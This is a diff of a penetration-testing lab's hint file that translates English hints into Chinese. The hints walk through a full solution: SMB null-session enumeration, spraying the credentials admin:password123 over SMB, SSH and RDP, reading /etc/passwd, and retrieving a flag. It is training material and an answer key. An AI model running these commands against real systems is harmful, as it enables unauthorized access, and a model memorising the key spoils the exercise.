@@ -27,16 +27,13 @@ hints:
   - id: 1
     unlock_after_minutes: 0
     text: |
-      ## Understanding a Complete Windows Penetration Test
+      ## 理解一次完整的 Windows 渗透测试
 
-      A **penetration test (pentest)** is a comprehensive, authorized security
-      assessment that simulates real-world attacks against a target system or
-      network. This lab represents the capstone exercise - combining every
-      technique you have learned into a single, structured engagement.
+      **渗透测试（pentest）** 是一次全面的、经授权的安全评估，它模拟针对目标系统或网络的真实攻击。本靶场是整个课程的收官练习 —— 把你学过的每一项技术整合进一次结构化的演练。
 
-      ### Penetration Testing Methodology
+      ### 渗透测试方法论
 
-      Professional pentests follow a structured methodology:
+      专业的渗透测试遵循结构化方法论：
 
       ```
       Phase 1: Reconnaissance      --> Passive & active information gathering
@@ -47,41 +44,40 @@ hints:
       Phase 6: Reporting            --> Document findings & recommendations
       ```
 
-      ### Services and Configuration
+      ### 服务与配置
 
-      | Service | Port | Key Details |
+      | 服务 | 端口 | 关键细节 |
       |---------|------|-------------|
-      | SMB | 445 | Guest access on IPC$, authenticated "private" share |
-      | RDP | 3389 | Authenticated access |
-      | SSH | 22 | Authenticated access |
+      | SMB | 445 | IPC$ 上启用 guest 访问，"private" 共享需认证 |
+      | RDP | 3389 | 需认证访问 |
+      | SSH | 22 | 需认证访问 |
 
-      ### Special Configuration: "map to guest = Bad User"
+      ### 特殊配置："map to guest = Bad User"
 
-      This SMB server has `map to guest = Bad User` configured. This means:
-      - Invalid usernames are **mapped to the guest account** instead of rejected
-      - This allows **null session enumeration** via IPC$
-      - Attackers can enumerate users, shares, and policies without credentials
-      - Valid usernames prompt for authentication normally
+      这台 SMB 服务器配置了 `map to guest = Bad User`。这意味着：
+      - 无效用户名会被**映射到 guest 账户**，而不是被拒绝
+      - 这使得可以通过 IPC$ 进行**空会话枚举**
+      - 攻击者无需凭据即可枚举用户、共享和策略
+      - 有效用户名则会正常提示进行认证
 
-      ### Your Goal
+      ### 你的目标
 
-      Execute a complete penetration test from reconnaissance through
-      post-exploitation, demonstrating the full attack chain.
+      执行一次从侦察到后渗透的完整渗透测试，展示完整的攻击链。
 
   - id: 2
     unlock_after_minutes: 5
     text: |
-      ## Tools for a Complete Penetration Test
+      ## 完整渗透测试所需工具
 
-      ### Install the Full Toolkit
+      ### 安装完整工具集
       ```bash
       sudo apt install nmap smbclient crackmapexec freerdp2-x11 \
         openssh-client enum4linux smbmap ldap-utils
       ```
 
-      ### Phase 1: Reconnaissance Tools
+      ### 阶段 1：侦察工具
 
-      **nmap - Network Scanner:**
+      **nmap —— 网络扫描器：**
       ```bash
       # Service detection with scripts
       nmap -sV -sC -p 22,445,3389 <target>
@@ -94,56 +90,55 @@ hints:
       nmap --script smb-os-discovery -p 445 <target>
       ```
 
-      ### Phase 2: Enumeration Tools
+      ### 阶段 2：枚举工具
 
-      **enum4linux - SMB/NetBIOS Enumeration:**
+      **enum4linux —— SMB/NetBIOS 枚举：**
       ```bash
       enum4linux -a <target>
       ```
 
-      **smbmap - Share Mapping:**
+      **smbmap —— 共享映射：**
       ```bash
       smbmap -H <target>
       smbmap -H <target> -u admin -p password123
       ```
 
-      **smbclient - Share Interaction:**
+      **smbclient —— 共享交互：**
       ```bash
       smbclient -L //<target> -N
       smbclient -L //<target> -U admin%password123
       ```
 
-      ### Phase 3-4: Exploitation Tools
+      ### 阶段 3-4：利用工具
 
-      **crackmapexec - Multi-Protocol Testing:**
+      **crackmapexec —— 多协议测试：**
       ```bash
       crackmapexec smb <target> -u admin -p password123
       crackmapexec ssh <target> -u admin -p password123
       crackmapexec rdp <target> -u admin -p password123
       ```
 
-      **xfreerdp / ssh - Access Tools:**
+      **xfreerdp / ssh —— 访问工具：**
       ```bash
       xfreerdp /v:<target> /u:admin /p:password123 /cert:ignore
       ssh admin@<target>
       ```
 
-      ### Key Strategy
+      ### 关键策略
 
-      Start with null session enumeration (no credentials) to discover
-      usernames and shares, then test credentials across all services.
+      先用空会话枚举（不带凭据）发现用户名和共享，然后对所有服务测试凭据。
 
   - id: 3
     unlock_after_minutes: 10
     text: |
-      ## Practical Penetration Test Examples
+      ## 渗透测试实战示例
 
-      ### Phase 1: Reconnaissance
+      ### 阶段 1：侦察
       ```bash
       nmap -sV -sC -p 22,445,3389 <target>
       ```
 
-      Expected output:
+      预期输出：
       ```
       PORT     STATE SERVICE       VERSION
       22/tcp   open  ssh           OpenSSH 8.x
@@ -151,26 +146,26 @@ hints:
       3389/tcp open  ms-wbt-server xrdp
       ```
 
-      ### Phase 2: Null Session Enumeration
+      ### 阶段 2：空会话枚举
 
-      Because of `map to guest = Bad User`, null sessions work:
+      由于设置了 `map to guest = Bad User`，空会话可以生效：
       ```bash
       # Enumerate with null session
       enum4linux -a <target>
       ```
 
-      This reveals:
-      - Available shares (IPC$, private)
-      - User accounts
-      - Password policies
-      - OS information
+      这会揭示：
+      - 可用的共享（IPC$、private）
+      - 用户账户
+      - 密码策略
+      - 操作系统信息
 
       ```bash
       # List shares anonymously
       smbclient -L //<target> -N
       ```
 
-      Expected output:
+      预期输出：
       ```
       Sharename       Type      Comment
       ---------       ----      -------
@@ -184,26 +179,24 @@ hints:
       nmap --script smb-enum-shares -p 445 <target>
       ```
 
-      ### Phase 3: Vulnerability Identification
+      ### 阶段 3：识别漏洞
 
-      Key findings from enumeration:
-      - **Null session access** enabled (map to guest = Bad User)
-      - **IPC$ accessible** without credentials
-      - **User accounts** discoverable through enumeration
-      - **Private share** requires authentication
+      枚举得到的关键发现：
+      - **空会话访问**已启用（map to guest = Bad User）
+      - 无需凭据即可**访问 IPC$**
+      - **用户账户**可通过枚举发现
+      - **private 共享**需要认证
 
-      ### Key Insight
+      ### 关键思路
 
-      The null session enumeration reveals usernames. Combined with common
-      password testing, this provides the full credential chain. The username
-      `admin` with password `password123` is the target credential.
+      空会话枚举揭示了用户名。再结合常见密码测试，就能构成完整的凭据链。用户名 `admin` 配密码 `password123` 正是目标凭据。
 
   - id: 4
     unlock_after_minutes: 15
     text: |
-      ## Step-by-Step Complete Penetration Test Workflow
+      ## 完整渗透测试分步工作流程
 
-      ### Phase 1: Reconnaissance
+      ### 阶段 1：侦察
       ```bash
       # Service scan
       nmap -sV -sC -p 22,445,3389 <target>
@@ -212,7 +205,7 @@ hints:
       nmap --script smb-os-discovery,smb-enum-shares,smb-enum-users -p 445 <target>
       ```
 
-      ### Phase 2: Enumeration (Null Session)
+      ### 阶段 2：枚举（空会话）
       ```bash
       # Comprehensive null session enumeration
       enum4linux -a <target>
@@ -227,7 +220,7 @@ hints:
       smbclient //<target>/IPC$ -N
       ```
 
-      ### Phase 3: Credential Testing
+      ### 阶段 3：凭据测试
       ```bash
       # Test admin:password123 on all services
       crackmapexec smb <target> -u admin -p password123
@@ -235,7 +228,7 @@ hints:
       crackmapexec rdp <target> -u admin -p password123
       ```
 
-      ### Phase 4: Exploitation
+      ### 阶段 4：利用
       ```bash
       # Access SMB shares with credentials
       smbclient -L //<target> -U admin%password123
@@ -248,7 +241,7 @@ hints:
       # Password: password123
       ```
 
-      ### Phase 5: Post-Exploitation
+      ### 阶段 5：后渗透
       ```bash
       # Once connected via SSH, gather information
       whoami
@@ -263,72 +256,72 @@ hints:
       cat /etc/passwd
       ```
 
-      ### Phase 6: Documentation
+      ### 阶段 6：记录
 
-      Document the complete attack chain:
-      1. Null session enumeration revealed users and shares
-      2. Credential testing confirmed admin:password123 on all services
-      3. SSH access provided full system compromise
-      4. Flag retrieved from /tmp/private/flag.txt
+      记录完整的攻击链：
+      1. 空会话枚举揭示了用户和共享
+      2. 凭据测试确认 admin:password123 在全部服务上有效
+      3. SSH 访问带来了对系统的完全控制
+      4. 从 /tmp/private/flag.txt 取得了 Flag
 
   - id: 5
     unlock_after_minutes: 20
     text: |
-      ## Exact Commands to Solve This Lab
+      ## 解出本靶场的准确命令
 
-      ### 1. Reconnaissance Scan
+      ### 1. 侦察扫描
       ```bash
       nmap -sV -sC -p 22,445,3389 <target>
       ```
 
-      ### 2. Null Session Enumeration
+      ### 2. 空会话枚举
       ```bash
       enum4linux -a <target>
       smbclient -L //<target> -N
       ```
 
-      ### 3. Test Credentials on All Services
+      ### 3. 在全部服务上测试凭据
       ```bash
       crackmapexec smb <target> -u admin -p password123
       crackmapexec ssh <target> -u admin -p password123
       crackmapexec rdp <target> -u admin -p password123
       ```
 
-      ### 4. Enumerate SMB Shares (Authenticated)
+      ### 4. 枚举 SMB 共享（已认证）
       ```bash
       smbclient -L //<target> -U admin%password123
       crackmapexec smb <target> -u admin -p password123 --shares
       ```
 
-      ### 5. Connect via SSH and Read the Flag
+      ### 5. 通过 SSH 连接并读取 Flag
       ```bash
       ssh admin@<target>
       ```
-      Password: `password123`
+      密码：`password123`
 
-      Once connected:
+      连接后：
       ```bash
       cat /tmp/private/flag.txt
       ```
 
-      ### Alternative: CrackMapExec Command Execution
+      ### 备选方案：CrackMapExec 执行命令
       ```bash
       crackmapexec ssh <target> -u admin -p password123 -x "cat /tmp/private/flag.txt"
       ```
 
-      ### Alternative: One-Shot SSH
+      ### 备选方案：一次性 SSH 命令
       ```bash
       sshpass -p 'password123' ssh -o StrictHostKeyChecking=no admin@<target> "cat /tmp/private/flag.txt"
       ```
 
-      ### Alternative: Via SMB Share
+      ### 备选方案：通过 SMB 共享
       ```bash
       smbclient //<target>/private -U admin%password123 -c "ls"
       # If flag is in the share:
       smbclient //<target>/private -U admin%password123 -c "more flag.txt"
       ```
 
-      ### Alternative: Via RDP
+      ### 备选方案：通过 RDP
       ```bash
       xfreerdp /v:<target> /u:admin /p:password123 /cert:ignore
       # Open terminal, run: cat /tmp/private/flag.txt
@@ -337,9 +330,9 @@ hints:
   - id: 6
     unlock_after_minutes: 25
     text: |
-      ## Complete Solution Walkthrough
+      ## 完整解法逐步讲解
 
-      ### Full Penetration Test Sequence
+      ### 完整渗透测试序列
 
       ```bash
       # === PHASE 1: RECONNAISSANCE ===
@@ -391,7 +384,7 @@ hints:
       # Output: OCR{...}
       ```
 
-      ### Complete Attack Chain
+      ### 完整攻击链
 
       ```
       Null Session Enum  --> Discovered users, shares, "map to guest" config
@@ -403,26 +396,24 @@ hints:
       Post-Exploitation  --> Retrieved flag from /tmp/private/flag.txt
       ```
 
-      ### Pentest Findings Summary
+      ### 渗透测试发现小结
 
-      | # | Finding | Severity | Evidence |
+      | # | 发现 | 严重程度 | 证据 |
       |---|---------|----------|----------|
-      | 1 | Null session enumeration | High | `map to guest = Bad User` |
-      | 2 | User enumeration via IPC$ | Medium | enum4linux reveals users |
-      | 3 | Weak credentials | Critical | admin:password123 |
-      | 4 | Credential reuse | Critical | Same creds on SMB/SSH/RDP |
-      | 5 | Sensitive data exposure | High | Flag in /tmp/private/flag.txt |
+      | 1 | 空会话枚举 | 高 | `map to guest = Bad User` |
+      | 2 | 通过 IPC$ 枚举用户 | 中 | enum4linux 揭示用户 |
+      | 3 | 弱凭据 | 严重 | admin:password123 |
+      | 4 | 凭据重用 | 严重 | 相同凭据在 SMB/SSH/RDP 上有效 |
+      | 5 | 敏感数据暴露 | 高 | Flag 位于 /tmp/private/flag.txt |
 
-      ### Key Takeaways
+      ### 关键要点
 
-      - This lab demonstrates the complete penetration testing methodology
-      - Null session enumeration (Phase 2) was possible due to the
-        `map to guest = Bad User` misconfiguration
-      - The same weak credentials worked across all three services
-      - SSH provided the most direct path to flag retrieval
-      - In a real engagement, each finding would be documented with
-        severity ratings and remediation recommendations
-      - Submit the flag value in the format `OCR{...}`
+      - 本靶场展示了完整的渗透测试方法论
+      - 之所以能进行空会话枚举（阶段 2），是因为 `map to guest = Bad User` 配置不当
+      - 同一组弱凭据在全部三个服务上都有效
+      - SSH 提供了取得 Flag 最直接的路径
+      - 在真实演练中，每项发现都会连同严重程度评级与修复建议一并记录
+      - 请按 `OCR{...}` 的格式提交 Flag 值
 
 credentials:
   - username: "admin"
